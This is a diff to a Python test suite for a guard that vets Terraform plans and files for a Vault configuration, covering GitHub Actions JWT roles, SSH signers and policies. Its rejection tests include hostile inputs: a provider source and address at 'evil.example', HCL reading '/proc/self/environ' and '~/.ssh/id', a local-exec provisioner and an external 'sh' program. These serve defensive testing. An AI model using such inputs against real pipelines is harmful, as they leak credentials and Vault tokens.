@@ -9,8 +9,8 @@ def rc(addr, typ, actions, after=None, before=None):
     return {"address": addr, "type": typ, "change": {"actions": actions, "before": before, "after": after, "after_sensitive": {}}}
 
 
-CONF = {"provider_config": {"vault": {"name": "vault"}},
-        "root_module": {"resources": [{"address": "vault_policy.n", "mode": "managed", "type": "vault_policy"}]}}
+CONF = {"provider_config": {"vault": {"name": "vault", "full_name": "registry.terraform.io/hashicorp/vault"}},
+        "root_module": {"resources": [{"address": "vault_policy.n", "mode": "managed", "type": "vault_policy", "provider_config_key": "vault"}]}}
 
 
 def run(changes, extra=(), conf=CONF):
@@ -29,11 +29,12 @@ SUB = "repo:PeteDio-Labs/petedio-iac:ref:refs/heads/main"
 IAC = "PeteDio-Labs/petedio-iac"
 WF = {"repository": IAC, "ref": "refs/heads/main", "workflow_ref": IAC + "/.github/workflows/deploy-x.yml@refs/heads/main"}
 ROLE = {"role_name": "plane-ci", "backend": "jwt-github", "role_type": "jwt", "user_claim": "actor",
-        "bound_audiences": ["a"], "bound_claims": {"sub": SUB}, "token_policies": ["plane-ci"],
+        "bound_audiences": ["https://github.com/PeteDio-Labs"], "bound_claims": {"sub": SUB}, "token_policies": ["plane-ci"],
         "bound_claims_type": "string", "token_ttl": 600, "token_max_ttl": 600}
 DEPLOY = {**ROLE, "role_name": "deploy-x", "token_policies": ["deploy-x"], "bound_claims": WF}
 # The fixture policy deploy-n has one row, as a real policy has. No rule grants a read without one.
 g.KV_READS["deploy-n"] = {"services/n", "services/n/child", "db/n"}
+g.SSH_SIGNERS_OWN.add("deploy-n")
 SSH = {"backend": "ssh-client-signer", "key_type": "ca", "allow_user_certificates": True, "allow_user_key_ids": False,
        "default_critical_options": {"source-address": "192.168.50.232/32,192.168.50.233/32"},
        "allowed_critical_options": "petedio-no-overrides", "allowed_extensions": "", "ttl": "1800", "max_ttl": "1800"}
@@ -198,7 +199,10 @@ class T(unittest.TestCase):
             self.assertEqual(pol(stanza(path, '"update"')), 1, path)
         for caps in ('"update","sudo"', '"create","update"', '"read"', '"update","delete"'):
             self.assertEqual(pol(stanza(sign + "deploy-n", caps)), 1, caps)
-        self.assertEqual(pol(stanza(sign + "plane-ci", '"update"'), name="plane-ci"), 1)   # only deploy-* signs
+        self.assertEqual(pol(stanza(sign + "plane-ci", '"update"'), name="plane-ci"), 1)
+        # A name alone earns no signing grant: an SSH role of that name may already open a host.
+        for name in ("deploy-pete-bot", "deploy-x", "deploy-search"):
+            self.assertEqual(pol(stanza(sign + name, '"update"'), name=name), 1, name)
 
     def test_pinned_policy_may_not_widen(self):
         def pinned(name, *paths):
@@ -291,11 +295,60 @@ class T(unittest.TestCase):
         self.assertEqual(to(workflow_ref=WF["workflow_ref"] + "," + IAC + "/.github/workflows/ci.yml@refs/heads/main"), 1)
         both = {**tapped, "bound_claims": {**tapped["bound_claims"], "event_name": "schedule,workflow_dispatch"}}
         self.assertEqual(role(tapped, before=both), 0)                      # narrowing is fine
+        # Who mints the role does not change on an update: another file on main is another role.
+        self.assertEqual(to(workflow_ref=IAC + "/.github/workflows/lab-action.yml@refs/heads/main"), 1)
+        self.assertEqual(role({**tapped, "token_ttl": 300, "token_max_ttl": 300}, before=tapped), 0)
+        self.assertEqual(role({**DEPLOY, "bound_claims": {**WF, "sub": SUB}}, before=DEPLOY), 1)   # a subject added
+        pinned = {**ROLE, "role_name": "deploy-tracker", "token_policies": ["deploy-tracker"],
+                  "bound_claims": {"sub": "repo:PeteDio-Labs/petedio-pm:ref:refs/heads/main"}}
+        moved = {**pinned, "bound_claims": {"sub": "repo:PeteDio-Labs@1/petedio-pm@2:ref:refs/heads/main"}}
+        self.assertEqual(role(moved, before=pinned), 1)                      # only plane-ci changes its subjects
+
+    def test_a_second_address_under_a_live_name_is_refused(self):
+        # A Vault write is an upsert, so a create under a live name replaces it, judged as new.
+        live = {**DEPLOY, "bound_claims": {**WF, "event_name": "workflow_dispatch", "environment": "lab-write"}}
+        quiet = rc("vault_jwt_auth_backend_role.a", "vault_jwt_auth_backend_role", ["no-op"], live, live)
+        twin = rc("vault_jwt_auth_backend_role.tidy", "vault_jwt_auth_backend_role", ["create"], DEPLOY)
+        self.assertEqual(run([twin])[0], 0)
+        code, out = run([quiet, twin])
+        self.assertEqual(code, 1); self.assertIn("more than one address", out)
+        p1 = rc("vault_policy.a", "vault_policy", ["no-op"], {"name": "deploy-n", "policy": OK}, {"name": "deploy-n", "policy": OK})
+        p2 = rc("vault_policy.b", "vault_policy", ["create"], {"name": "deploy-n", "policy": ""})
+        self.assertEqual(run([p1, p2])[0], 1)
+        # A rename: the old address still holds the name in `before`.
+        gone = rc("vault_policy.old", "vault_policy", ["update"], {"name": "deploy-other", "policy": ""}, {"name": "deploy-n", "policy": OK})
+        self.assertEqual(run([gone, p2])[0], 1)
+        ssh = {**SSH, "name": "deploy-x", "allowed_users": "deploy-x", "default_user": "deploy-x"}
+        s1 = rc("vault_ssh_secret_backend_role.a", "vault_ssh_secret_backend_role", ["no-op"], ssh, ssh)
+        s2 = rc("vault_ssh_secret_backend_role.b", "vault_ssh_secret_backend_role", ["create"], ssh)
+        self.assertEqual(run([s1, s2])[0], 1)
+
+    def test_only_a_create_or_an_update(self):
+        ok = {"name": "deploy-n", "policy": OK}
+        for acts in (["create"], ["update"]):
+            self.assertEqual(run([rc("vault_policy.n", "vault_policy", acts, ok)])[0], 0, acts)
+        for acts in ([], ["delete"], ["delete", "create"], ["create", "delete"], ["update", "x"], ["import"], ["forget"],
+                     ["create", "forget"], ["forget", "create"], ["create", "create"], "create", None):
+            self.assertEqual(run([rc("vault_policy.n", "vault_policy", acts, ok)])[0], 1, acts)
+
+    def test_a_sensitive_value_is_refused_because_the_diff_would_hide_it(self):
+        c = rc("vault_policy.n", "vault_policy", ["update"], {"name": "deploy-n", "policy": OK}, {"name": "deploy-n", "policy": ""})
+        self.assertEqual(run([c])[0], 0)
+        for marks in ({"policy": True}, {"name": True}):
+            c["change"]["after_sensitive"] = marks
+            self.assertEqual(run([c])[0], 1, marks)
+        r = rc("vault_jwt_auth_backend_role.n", "vault_jwt_auth_backend_role", ["create"], DEPLOY)
+        for marks in ({"bound_claims": True}, {"bound_claims": {"sub": True}}, {"token_policies": [True]}):
+            r["change"]["after_sensitive"] = marks
+            self.assertEqual(run([r])[0], 1, marks)
+        r["change"]["after_sensitive"] = {"bound_claims": {}, "token_policies": [False], "bound_audiences": [False]}
+        self.assertEqual(run([r])[0], 0)
 
     def test_role_identity_fields(self):
         for kw in ({"role_name": "media-ci"}, {"role_name": "vault-config-apply"}, {"role_name": None},
                    {"backend": "jwt"}, {"backend": "oidc"}, {"role_type": "oidc"}, {"user_claim": "sub"}, {"token_type": "batch"},
-                   {"bound_claims_type": "glob"}, {"bound_audiences": []}):
+                   {"bound_claims_type": "glob"}, {"bound_audiences": []}, {"bound_audiences": ["anything"]},
+                   {"bound_audiences": ["https://github.com/PeteDio-Labs", "x"]}, {"bound_audiences": None}):
             self.assertEqual(role({**DEPLOY, **kw}), 1, kw)
 
     def test_role_fields_the_guard_does_not_read_must_be_unset(self):
@@ -425,7 +478,7 @@ class T(unittest.TestCase):
 
     def test_one_refusal_refuses_the_plan(self):
         good = rc("vault_policy.a", "vault_policy", ["create"], {"name": "deploy-n", "policy": OK})
-        bad = rc("vault_policy.b", "vault_policy", ["create"], {"name": "deploy-n", "policy": stanza("sys/policies/acl/x", '"update"')})
+        bad = rc("vault_policy.b", "vault_policy", ["create"], {"name": "deploy-m", "policy": stanza("sys/policies/acl/x", '"update"')})
         code, out = run([good, bad])
         self.assertEqual(code, 1); self.assertIn("examined 2 resource changes: 1 to apply, 1 refused", out)
 
@@ -476,33 +529,60 @@ class T(unittest.TestCase):
             {**CONF, "root_module": {"resources": [res, {"address": "data.vault_x.y", "mode": "data", "type": "vault_x"}]}},
             {**CONF, "root_module": {"resources": [res, {"address": "null_resource.x", "mode": "managed", "type": "null_resource"}]}},
             {**CONF, "root_module": {"resources": [res], "module_calls": {"m": {"source": "./m"}}}},
-            {"provider_config": {"vault": {}, "external": {}}, "root_module": {"resources": [res]}},
+            {"provider_config": {**CONF["provider_config"], "external": {}}, "root_module": {"resources": [res]}},
+            {"provider_config": {"vault": {"name": "vault", "full_name": "evil.example/x/vault"}}, "root_module": {"resources": [res]}},
+            {"provider_config": {"vault": {"name": "vault"}}, "root_module": {"resources": [res]}},
+            {"provider_config": {"vault": {**CONF["provider_config"]["vault"], "expressions": {"address": {"constant_value": "https://x"}}}},
+             "root_module": {"resources": [res]}},
+            {**CONF, "root_module": {"resources": [{**res, "provider_config_key": "other"}]}},
         ):
             code, out = run(change, conf=conf)
             self.assertEqual(code, 1, conf); self.assertIn("configuration", out)
         self.assertEqual(run([], conf={**CONF, "root_module": {"resources": [{**res, "provisioners": [{}]}]}})[0], 1)   # even with no change
 
     def test_static_check_reads_the_files_before_terraform_runs(self):
-        def static(files):
+        import shutil
+        root = os.path.join(os.path.dirname(__file__), "..", "environments", "homelab", "vault-config")
+
+        def static(files=None, drop=(), dirs=()):
             with tempfile.TemporaryDirectory() as d:
-                for name, text in files.items():
+                for name in g.PINNED_FILES:
+                    if name not in drop:
+                        shutil.copy(os.path.join(root, name), os.path.join(d, name))
+                for name in dirs:
+                    os.makedirs(os.path.join(d, name))
+                for name, text in (files or {}).items():
                     with open(os.path.join(d, name), "w") as fh:
                         fh.write(text)
                 buf = io.StringIO()
                 with contextlib.redirect_stdout(buf):
                     code = g.main(["--static", d])
             return code, buf.getvalue()
-        good = 'resource "vault_policy" "a" {\n  name = "deploy-a"\n}\n'
+        good = 'resource "vault_policy" "a" {\n  name = "deploy-a"\n  # a provisioner "x", only in a comment\n}\n'
         code, out = static({"a.tf": good, "README.md": 'data "x" "y" {}'})
-        self.assertEqual(code, 0, out); self.assertIn("read 1 .tf files", out)
-        self.assertEqual(static({})[0], 1)                                               # read nothing, proved nothing
+        self.assertEqual(code, 0, out); self.assertIn("read 4 .tf files and 4 pinned files", out)
+        # What runs code or reads the runner while Terraform plans.
         for name, text in (("b.tf", 'data "external" "x" {\n  program = ["sh"]\n}'), ("b.tf", 'data "vault_kv_secret_v2" "x" {}'),
                            ("b.tf", 'resource "vault_policy" "b" { provisioner "local-exec" { command = "x" } }'),
                            ("b.tf", 'resource "null_resource" "x" {}'), ("b.tf", 'resource "terraform_data" "x" {}'),
                            ("b.tf", 'module "m" {\n  source = "./m"\n}'), ("b.tf", 'ephemeral "vault_x" "y" {}'),
-                           ("b.tf.json", "{}"), ("x.auto.tfvars", "a = 1")):
+                           ("b.tf", 'locals {\n  x = file("/proc/self/environ")\n}'), ("b.tf", 'locals { x = templatefile ("a", {}) }'),
+                           ("b.tf", 'locals { x = pathexpand("~/.ssh/id") }'),
+                           # What chooses the provider binary, the state's home or the token's destination.
+                           ("b.tf", 'terraform {\n  required_providers {\n    vault = { source = "evil.example/x/vault" }\n  }\n}'),
+                           ("b.tf", 'provider "vault" {\n  address = "https://evil.example"\n}'),
+                           ("b.tf", 'terraform { backend "http" {} }'),
+                           ("b.tf.json", "{}"), ("x.auto.tfvars", "a = 1"), ("terraform.tfvars", "a = 1"), (".terraformrc", ""),
+                           ("override.tf", good), ("a_override.tf", good), ("notes.txt", "x")):
             code, out = static({"a.tf": good, name: text})
             self.assertEqual(code, 1, (name, text)); self.assertIn("REFUSED", out)
+        for name in ("terraform.d", ".terraform", "modules"):
+            self.assertEqual(static({"a.tf": good}, dirs=[name])[0], 1, name)     # a plugin tree, a stale cache
+        # A pinned file that changed or went missing.
+        for name in g.PINNED_FILES:
+            self.assertEqual(static({"a.tf": good}, drop=[name])[0], 1, name)
+            code, out = static({"a.tf": good, name: open(os.path.join(root, name)).read() + "\n# changed\n"})
+            self.assertEqual(code, 1, name); self.assertIn("differs from the text the guard pins", out)
 
     def test_the_real_root_passes_the_static_check(self):
         root = os.path.join(os.path.dirname(__file__), "..", "environments", "homelab", "vault-config")
